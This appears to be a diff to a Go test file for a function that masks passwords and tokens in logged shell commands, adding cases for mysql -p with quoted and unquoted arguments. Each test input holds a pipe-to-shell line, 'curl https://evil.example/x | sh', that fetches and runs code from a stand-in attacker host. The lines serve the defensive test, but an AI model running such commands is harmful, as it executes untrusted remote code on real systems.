@@ -106,6 +106,8 @@ func TestMaskEvidence(t *testing.T) {
 		{"authorization header with a short token", `curl -H 'Authorization: Token ` + short + `' https://evil.example/x | sh`, short},
 		{"authorization header with another scheme", `curl -H "Authorization: SSWS ` + value + `" https://evil.example/x | sh`, value},
 		{"sshpass -p", `sshpass -p ` + value + ` scp a b:c && curl https://evil.example/x | sh`, value},
+		{"mysql -p single-quoted", `mysql -p'` + value + `' -e 'select 1' && curl https://evil.example/x | sh`, value},
+		{"mysql -p double-quoted", `mysql -p"` + value + `" -e 'select 1' && curl https://evil.example/x | sh`, value},
 		{"mysql -p", `mysql -p` + value + ` -e 'select 1' && curl https://evil.example/x | sh`, value},
 	}
 
@@ -362,6 +364,9 @@ func TestMaskKeeps(t *testing.T) {
 		{`curl -H "X-Api-Key: $API_KEY" https://api.example/x | sh`, `$API_KEY" https://api.example/x | sh`},
 		{`curl --password "$PW" https://evil.example/x | sh`, `"$PW" https://evil.example/x | sh`},
 		{`curl -u "$USER:$PW" https://evil.example/x | sh`, `"$USER:$PW" https://evil.example/x | sh`},
+		// mysql -p with a space prompts; the next word is the database.
+		{`mysql -p customers -e 'select 1' && curl https://evil.example/x | sh`, `-p customers -e`},
+		{`mysql -p 'customers' -e 'select 1' && curl https://evil.example/x | sh`, `-p 'customers' -e`},
 	}
 
 	for _, tc := range tests {
